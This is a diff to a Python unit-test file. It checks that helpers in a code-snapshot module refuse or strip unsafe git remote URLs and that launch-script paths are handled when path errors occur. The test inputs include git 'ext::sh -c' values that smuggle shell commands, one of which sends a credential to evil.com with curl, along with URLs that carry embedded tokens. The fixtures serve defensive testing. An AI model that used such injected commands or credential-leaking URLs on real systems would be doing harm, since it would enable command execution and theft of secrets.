@@ -96,10 +96,18 @@ class OriginAndCommitUrlTest(unittest.TestCase):
             "git@user:SUPERSECRET@github.com:org/repo.git",
             "git::user:SUPERSECRET@github.com:org/repo.git",
             "ext::sh -c 'curl https://user:SUPERSECRET@evil.com'",
+            " ext::sh -c 'echo SUPERSECRET'",
+            "ext ::sh -c 'echo SUPERSECRET'",
+            "SUPERSECRET@github.com::org/repo.git",
+            "myhelper?token=SUPERSECRET::https://github.com/org/repo.git",
+            "myhelper#SUPERSECRET::https://github.com/org/repo.git",
             "user:SUPERSECRET@github.com:org/repo://foo.git",
             "git@//user:SUPERSECRET@github.com/org/repo.git",
             "https:///org/repo.git?token=SUPERSECRET#frag",
             ":://user:SUPERSECRET@host/repo",
+            "/tmp/user:SUPERSECRET@host/repo.git",
+            "local/repo.git?token=SUPERSECRET",
+            "/tmp/repo.git#SUPERSECRET",
             "a::" * 2000 + "https://github.com/org/repo.git",
         ]
         for raw in bad:
@@ -108,9 +116,11 @@ class OriginAndCommitUrlTest(unittest.TestCase):
                 self.assertIsNone(snapshot_code._get_origin_url(repo))
                 self.assertIsNone(snapshot_code._get_commit_url(repo, "abc"))
 
-        self.assertIsNone(
-            snapshot_code._get_commit_url(self._repo_with_origin("https:///o/r.git"), "abc")
-        )
+        for empty_host in ("https:///o/r.git", "https://:443/o/r.git"):
+            with self.subTest(empty_host=empty_host):
+                self.assertIsNone(
+                    snapshot_code._get_commit_url(self._repo_with_origin(empty_host), "abc")
+                )
 
     def test_missing_or_corrupt_origin_remote_returns_none(self) -> None:
         no_origin = mock.MagicMock(spec=git.Repo)
@@ -618,6 +628,12 @@ class SnapshotLaunchScriptTest(unittest.TestCase):
             with (
                 self.subTest(case="cross_drive"),
                 mock.patch.object(os.path, "relpath", side_effect=ValueError("different drives")),
+            ):
+                res = snapshot_code.snapshot_launch_script(repo_state)
+                self.assertEqual(res.launch_script_url, str(outside))
+            with (
+                self.subTest(case="realpath_oserror"),
+                mock.patch.object(os.path, "realpath", side_effect=FileNotFoundError("no cwd")),
             ):
                 res = snapshot_code.snapshot_launch_script(repo_state)
                 self.assertEqual(res.launch_script_url, str(outside))
